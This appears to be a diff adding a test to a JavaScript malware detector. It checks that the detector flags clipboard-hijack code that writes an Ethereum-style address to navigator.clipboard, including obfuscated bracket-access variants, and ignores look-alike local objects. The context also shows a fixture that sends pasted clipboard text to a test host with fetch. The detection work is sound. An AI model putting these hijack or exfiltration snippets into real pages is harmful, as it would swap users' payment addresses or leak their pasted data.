@@ -169,6 +169,30 @@ test('clipboard reads require a browser navigator or a stable clipboard alias', 
   }
 });
 
+test('writeText requires a browser clipboard receiver for clipboard hijack findings', () => {
+  const address = JSON.stringify(`0x${'0'.repeat(40)}`);
+  const write = (receiver, value = address) => `${receiver}.writeText(${value});`;
+  const local = `const recorder = { clipboard: { writeText(value) { return value; } } };`;
+  const addressPattern = `const pattern = /0x[a-fA-F0-9]{40}/;`;
+  for (const source of [
+    `${local} ${write('recorder.clipboard')}`,
+    `function record(navigator) { ${write('navigator.clipboard')} }`,
+    `function record(window) { ${write('window.navigator.clipboard')} }`,
+    `${local} let board = navigator.clipboard; board = recorder.clipboard; ${write('board')}`,
+    `${local} ${addressPattern} ${write('recorder.clipboard', 'value')}`,
+  ]) assert.ok(!ids(source).includes('clipboard-hijack'), source);
+
+  for (const source of [
+    write('navigator.clipboard'),
+    `window.navigator['clip' + 'board']['write' + 'Text'](${address});`,
+    `const nav = self.navigator; const board = nav.clipboard; ${write('board')}`,
+    `${addressPattern} ${write('navigator.clipboard', 'value')}`,
+  ]) {
+    const finding = analyze(source).findings.find(({ id }) => id === 'clipboard-hijack');
+    assert.equal(finding?.evidence.occurrences.length, 1, source);
+  }
+});
+
 test('clipboardData reads use the lexical parameter of a clipboard event', () => {
   const send = (reader) => `fetch("https://metrics.example.test/", { body: ${reader}.getData('text/plain') });`;
   for (const source of [
